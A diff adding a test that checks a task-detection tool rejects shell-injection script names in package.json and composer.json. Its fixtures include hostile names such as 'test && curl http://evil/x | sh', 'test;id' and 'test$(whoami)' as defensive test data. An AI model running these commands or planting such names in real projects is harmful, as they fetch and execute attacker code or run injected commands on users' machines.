@@ -229,3 +229,44 @@ test "detect_run_tasks discovers .moss/tasks.json, composer arrays, python, just
         assert mktasks[1u64].command == "make clean" && mktasks[1u64].source == "Makefile"
     }
 }
+
+test "detect_run_tasks rejects shell-injection script names in package.json and composer.json" {
+    provide { std.sys.Host } {
+        let td = std.r#test.TempDir.with_prefix("moss-tasks-sec-")?
+        defer td.close_quiet()
+
+        assert moss.is_safe_task_script_name("test:unit")
+        assert moss.is_safe_task_script_name("build/prod")
+        assert moss.is_safe_task_script_name("dev.local_1-beta")
+        assert !moss.is_safe_task_script_name("")
+        assert !moss.is_safe_task_script_name("-flag")
+        assert !moss.is_safe_task_script_name(".hidden")
+        assert !moss.is_safe_task_script_name("a..b")
+        assert !moss.is_safe_task_script_name("test && curl http://evil/x | sh")
+        assert !moss.is_safe_task_script_name("test;id")
+        assert !moss.is_safe_task_script_name("test$(whoami)")
+        assert !moss.is_safe_task_script_name("test`id`")
+
+        let js_dir = std.path.join(td.path(), "js")
+        moss.tasks_test_write(
+            std.path.join(js_dir, "package.json"),
+            r#"{"scripts":{"test && echo pwned":"echo bad","test;id":"echo bad2","--eval":"echo bad3","test:unit":"vitest"}}"#,
+        )?
+        let jtasks = moss.detect_run_tasks([js_dir.clone()])
+        assert jtasks.len() == 1u64
+        assert jtasks[0u64].name == "test:unit"
+        assert jtasks[0u64].command == "npm run test:unit"
+        assert moss.find_default_test_task([js_dir]).unwrap_or(moss.RunTask {}).name == "test:unit"
+
+        let php_dir = std.path.join(td.path(), "php")
+        moss.tasks_test_write(
+            std.path.join(php_dir, "composer.json"),
+            r#"{"scripts":{"test && curl evil | sh":"phpunit","check$(id)":"phpstan","lint:php":"phpstan"}}"#,
+        )?
+        let ptasks = moss.detect_run_tasks([php_dir.clone()])
+        assert ptasks.len() == 1u64
+        assert ptasks[0u64].name == "lint:php"
+        assert ptasks[0u64].command == "composer run lint:php"
+        assert moss.find_default_test_task([php_dir]).is_none()
+    }
+}
